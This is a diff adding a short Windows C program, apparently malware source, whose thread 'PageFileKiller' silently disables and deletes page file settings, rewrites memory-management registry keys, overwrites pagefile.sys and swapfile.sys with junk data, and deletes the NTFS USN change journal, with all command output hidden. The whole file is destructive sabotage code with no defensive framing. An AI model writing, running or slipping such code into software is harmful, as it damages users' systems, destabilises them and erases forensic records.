@@ -1,0 +1,27 @@
+#include <windows.h>
+DWORD WINAPI PageFileKiller(LPVOID lpParam){
+    system("wmic computersystem where name=\"%computername%\" set AutomaticManagedPagefile=False > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Memory Management",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=0;RegSetValueExA(hKey,"PagingFiles",0,REG_MULTI_SZ,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"ExistingPageFiles",0,REG_MULTI_SZ,(BYTE*)&val,4);RegCloseKey(hKey);
+    HANDLE hPf = CreateFileA("C:\\pagefile.sys",GENERIC_WRITE,FILE_SHARE_READ,NULL,OPEN_ALWAYS,0,NULL);
+    if(hPf!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,1073741824,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xDE,1073741824);DWORD w;WriteFile(hPf,b,1073741824,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hPf);}
+    system("fsutil behavior set disablelastaccess 1 > nul 2>&1");
+    system("fsutil behavior set memoryusage 0 > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Memory Management\" /v ClearPageFileAtShutdown /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Memory Management\" /v DisablePagingExecutive /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Memory Management\" /v LargeSystemCache /t REG_DWORD /d 1 /f > nul 2>&1");
+    system("wmic pagefile delete > nul 2>&1");
+    system("wmic pagefileset where name='C:\\\\pagefile.sys' delete > nul 2>&1");
+    system("fsutil usn deletejournal /D C: > nul 2>&1");
+    HANDLE hSwap = CreateFileA("C:\\swapfile.sys",GENERIC_WRITE,FILE_SHARE_READ,NULL,OPEN_ALWAYS,0,NULL);
+    if(hSwap!=INVALID_HANDLE_VALUE){
+        BYTE b[65536];memset(b,0xFF,65536);DWORD w;
+        for(int i=0;i<10000;i++)WriteFile(hSwap,b,65536,&w,NULL);
+        CloseHandle(hSwap);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,PageFileKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
